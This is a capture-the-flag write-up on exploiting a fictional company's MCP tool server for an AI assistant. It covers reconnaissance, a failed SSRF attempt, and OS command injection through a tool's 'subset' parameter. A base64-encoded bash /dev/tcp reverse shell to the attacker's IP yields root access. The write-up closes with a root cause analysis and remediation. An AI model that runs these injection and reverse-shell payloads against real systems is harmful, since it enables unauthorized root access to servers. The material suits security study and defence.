@@ -1,0 +1,219 @@
+ (, Offensive / AI Security)
+
+Scenario: NovaMind Inc. deployed an internal AI assistant platform ("NovaMind AI") built on a custom Model Context Protocol (MCP) server. Objective: find exploitable weaknesses and read the flag on the host machine.
+
+Environment
+
+Ops Box (attacker pivot): 13.50.5.150
+IT Perimeter / target: MCP Server at 176.16.47.109
+Attacker machine: Kali, IP 176.16.47.108
+1 flag, 150 points
+1. Recon — Nmap
+bash
+nmap -sS -sV -sC -A -T4 176.16.47.109
+
+Output (key parts):
+
+PORT     STATE SERVICE  VERSION
+22/tcp   open  ssh      OpenSSH 8.9p1 Ubuntu 3ubuntu0.13 (Ubuntu Linux; protocol 2.0)
+443/tcp  open  ssl/http nginx 1.29.6
+|_http-title: NovaMind AI — Internal Assistant
+| ssl-cert: Subject: commonName=ai.novamind.internal/organizationName=NovaMind Inc
+9090/tcp open  http     Uvicorn
+|_http-title: Site doesn't have a title (text/plain; charset=utf-8).
+OS details: Linux 5.4 - 5.15
+
+Takeaways:
+
+443 hosts the NovaMind AI chat assistant (smollm2 model, internal use).
+9090 runs Uvicorn (Python ASGI), with no title — a strong hint of a raw API/MCP server rather than a normal web app.
+2. Discovering the MCP endpoint
+bash
+curl -s -i http://176.16.47.109:9090/
+HTTP/1.1 404 Not Found
+
+Directory brute-force:
+
+bash
+gobuster dir -u http://176.16.47.109:9090 -w /usr/share/wordlists/dirb/common.txt -t 30
+mcp                  (Status: 406) [Size: 126]
+
+Confirms an MCP server using Streamable HTTP transport (JSON-RPC 2.0 over HTTP/SSE):
+
+json
+{"jsonrpc":"2.0","id":"server-error","error":{"code":-32600,"message":"Not Acceptable: Client must accept text/event-stream"}}
+3. MCP protocol handshake
+3.1 initialize
+bash
+curl -s -i http://176.16.47.109:9090/mcp \
+  -H "Content-Type: application/json" \
+  -H "Accept: application/json, text/event-stream" \
+  -d '{
+    "jsonrpc": "2.0",
+    "id": 1,
+    "method": "initialize",
+    "params": {
+      "protocolVersion": "2024-11-05",
+      "capabilities": {},
+      "clientInfo": {"name": "kali-client", "version": "1.0"}
+    }
+  }'
+
+Response:
+
+json
+{"jsonrpc":"2.0","id":1,"result":{"protocolVersion":"2024-11-05",
+ "capabilities":{"experimental":{},"prompts":{"listChanged":false},
+ "resources":{"subscribe":false,"listChanged":false},"tools":{"listChanged":false}},
+ "serverInfo":{"name":"NovaMind AI Platform","version":"1.26.0"},
+ "instructions":"Internal MCP server for NovaMind AI agent tools. Provides access to knowledge base search, document processing, model evaluation, and infrastructure monitoring."}}
+
+mcp-session-id returned in the response header, e.g. 51d97d1eadcb4a8380f49d4819ce3444.
+
+3.2 notifications/initialized
+bash
+SESSION="<mcp-session-id>"
+curl -s -i http://176.16.47.109:9090/mcp \
+  -H "Content-Type: application/json" \
+  -H "Accept: application/json, text/event-stream" \
+  -H "mcp-session-id: $SESSION" \
+  -d '{"jsonrpc":"2.0","method":"notifications/initialized"}'
+HTTP/1.1 202 Accepted
+
+Note: the session expires after ~15 minutes; re-run initialize to get a fresh mcp-session-id if a call returns "Session not found".
+
+3.3 tools/list
+bash
+curl -s http://176.16.47.109:9090/mcp \
+  -H "Content-Type: application/json" \
+  -H "Accept: application/json, text/event-stream" \
+  -H "mcp-session-id: $SESSION" \
+  -d '{"jsonrpc":"2.0","id":2,"method":"tools/list"}'
+
+5 tools returned:
+
+Tool	Parameters	Notes
+search_knowledge_base	query, collection, top_k	RAG search
+fetch_knowledge_source	url, extract_text	fetches a URL for RAG ingestion (SSRF candidate)
+run_model_evaluation	model_name, benchmark, subset, num_samples	runs an eval harness (vulnerable tool)
+query_llm_metrics	metric, time_range, api_key	requires an API key
+check_model_registry	action	lists deployed models
+4. Dead end: SSRF via fetch_knowledge_source
+
+Tried to pivot into the internal network:
+
+bash
+curl -s http://176.16.47.109:9090/mcp -H "Content-Type: application/json" -H "Accept: application/json, text/event-stream" -H "mcp-session-id: $SESSION" \
+  -d '{"jsonrpc":"2.0","id":5,"method":"tools/call","params":{"name":"fetch_knowledge_source","arguments":{"url":"http://127.0.0.1:9090/mcp","extract_text":false}}}'
+json
+{"error": "Access to 127.0.0.1 is blocked by security policy"}
+
+Tested RFC1918/loopback bypass attempts (decimal IP, octal, hex, localhost, 0.0.0.0, ::1, 169.254.169.254 metadata, file://): all blocked, including the dynamic hostnames leaked by check_model_registry (ollama, classifier.internal, embedder.internal — unresolvable from this container, different docker network). A full /24 sweep over the MCP server's own fetch tool also produced nothing new.
+
+Conclusion: the SSRF filter is solid (DNS resolution + IP-range check). This was a dead end — pivoted to testing the other tools directly.
+
+5. Finding the real vulnerability: command injection in run_model_evaluation
+
+run_model_evaluation's description ("Executes the evaluation harness with the specified configuration") strongly suggested a subprocess/os.system call. model_name and benchmark are validated against an allow-list, but subset is not.
+
+5.1 Confirming code execution
+bash
+curl -s http://176.16.47.109:9090/mcp -H "Content-Type: application/json" -H "Accept: application/json, text/event-stream" -H "mcp-session-id: $SESSION" \
+  -d '{"jsonrpc":"2.0","id":51,"method":"tools/call","params":{"name":"run_model_evaluation","arguments":{"model_name":"smollm2","subset":"$(id)"}}}'
+
+Output:
+
+Evaluating model=smollm2 benchmark=mmlu subset=uid=0(root) gid=0(root) groups=0(root) samples=100
+Benchmark started at:
+Sun Dec 20 15:49:58 UTC 2026
+Results:
+{"model": "smollm2", "benchmark": "mmlu", "score": 0.73, "samples": 100}
+
+$(id) executed server-side and the output (uid=0(root)...) was reflected inline — unauthenticated command injection, running as root.
+
+5.2 Filesystem enumeration
+bash
+curl -s http://176.16.47.109:9090/mcp -H "Content-Type: application/json" -H "Accept: application/json, text/event-stream" -H "mcp-session-id: $SESSION" \
+  -d '{"jsonrpc":"2.0","id":60,"method":"tools/call","params":{"name":"run_model_evaluation","arguments":{"model_name":"smollm2","subset":"$(ls -la / 2>&1)"}}}'
+
+Confirmed a Docker container (.dockerenv present), standard Linux FS layout.
+
+bash
+curl -s http://176.16.47.109:9090/mcp -H "Content-Type: application/json" -H "Accept: application/json, text/event-stream" -H "mcp-session-id: $SESSION" \
+  -d '{"jsonrpc":"2.0","id":63,"method":"tools/call","params":{"name":"run_model_evaluation","arguments":{"model_name":"smollm2","subset":"$(ls -la /root 2>&1)"}}}'
+total 24 drwx------ 1 root root 4096 Mar 12 2026 .
+... -rw-r----- 1 root root 42 Dec 20 01:39 proof.txt
+5.3 Reading the flag via injection
+bash
+curl -s http://176.16.47.109:9090/mcp -H "Content-Type: application/json" -H "Accept: application/json, text/event-stream" -H "mcp-session-id: $SESSION" \
+  -d '{"jsonrpc":"2.0","id":62,"method":"tools/call","params":{"name":"run_model_evaluation","arguments":{"model_name":"smollm2","subset":"$(cat /root/proof.txt 2>&1)"}}}'
+Evaluating model=smollm2 benchmark=mmlu subset=flag_5f94230d_6dda_407b_b97d_a6ab6ecea55b samples=100
+
+Flag: flag_5f94230d_6dda_407b_b97d_a6ab6ecea55b
+
+6. Upgrading to a full reverse shell
+6.1 Start a listener on Kali
+bash
+nc -lvnp 4444
+6.2 Trigger the reverse shell through the same injection point
+
+Base64-encoded payload avoids quoting issues inside the JSON body:
+
+bash
+echo -n 'bash -i >& /dev/tcp/176.16.47.108/4444 0>&1' | base64
+# YmFzaCAtaSA+JiAvZGV2L3RjcC8xNzYuMTYuNDcuMTA4LzQ0NDQgMD4mMQ==
+
+curl -s http://176.16.47.109:9090/mcp \
+  -H "Content-Type: application/json" \
+  -H "Accept: application/json, text/event-stream" \
+  -H "mcp-session-id: $SESSION" \
+  -d '{"jsonrpc":"2.0","id":71,"method":"tools/call","params":{"name":"run_model_evaluation","arguments":{"model_name":"smollm2","subset":"$(echo YmFzaCAtaSA+JiAvZGV2L3RjcC8xNzYuMTYuNDcuMTA4LzQ0NDQgMD4mMQ== | base64 -d | bash)"}}}'
+6.3 Shell caught
+└─$ nc -lvnp 4444
+Listening on 0.0.0.0 4444
+Connection received on 176.16.47.109 43738
+bash: cannot set terminal process group (1): Inappropriate ioctl for device
+bash: no job control in this shell
+root@2882e1cd11b0:/app# ls
+requirements.txt
+server.py
+root@2882e1cd11b0:/app# cd /root
+root@2882e1cd11b0:~# cat proof.txt
+flag_5f94230d_6dda_407b_b97d_a6ab6ecea55b
+
+Full interactive root shell confirmed inside container 2882e1cd11b0, same flag confirmed directly via cat.
+
+6.4 TTY upgrade (optional, for comfort)
+bash
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+# Ctrl+Z on Kali, then:
+stty raw -echo; fg
+# back in the shell:
+export TERM=xterm
+7. Root Cause Analysis
+
+The MCP server (/app/server.py) implements run_model_evaluation by building a shell command string and executing it (likely via subprocess.run(..., shell=True) or os.system). model_name and benchmark are checked against an allow-list before use, but subset is concatenated into the command without any sanitization or allow-listing, enabling arbitrary command injection via shell command substitution ($(...)), executed as root, with no authentication beyond the MCP session handshake.
+
+Vulnerability class: CWE-78 (OS Command Injection), reachable via an MCP tool call.
+Attack surface: Any MCP client (including the NovaMind AI assistant itself, or any application connecting to the exposed 9090/mcp endpoint) can trigger this.
+Impact: Full remote code execution as root inside the MCP server container.
+8. Indicators / Artifacts
+Type	Value
+Target	176.16.47.109
+MCP endpoint	http://176.16.47.109:9090/mcp
+Server identity	NovaMind AI Platform v1.26.0 (Uvicorn)
+Vulnerable tool	run_model_evaluation, parameter subset
+Flag location	/root/proof.txt
+Flag	flag_5f94230d_6dda_407b_b97d_a6ab6ecea55b
+Container ID	2882e1cd11b0
+9. Remediation
+Never build shell commands from user-controlled strings. Use parameterized subprocess calls (subprocess.run([...], shell=False)) with an explicit argument list.
+Apply strict allow-listing/validation to every parameter passed to the evaluation harness, not just model_name and benchmark.
+Run MCP tool-execution backends as a non-root, least-privilege user, ideally in a sandboxed/ephemeral container with no access to secrets.
+Require authentication/authorization on all MCP tool calls, not just sensitive-looking ones like query_llm_metrics.
+Keep the SSRF protections already observed on fetch_knowledge_source (DNS resolution + IP-range checks) — these worked correctly and should be used as the template for other input validation in this codebase.
+10. Lessons Learned
+MCP servers expose a structured, machine-readable "menu" of tools (tools/list) that makes attack-surface mapping very fast — always enumerate tools/list, resources/list, and prompts/list before diving into exploitation.
+A tool description like "Executes the evaluation harness with the specified configuration" is a strong signal of a subprocess call worth fuzzing.
+Not every parameter of a tool call gets the same validation — test each parameter independently, even if the "obvious" one is protected.
+A well-guarded SSRF point can coexist with a trivially injectable parameter elsewhere on the same tool; don't stop at the first dead end.
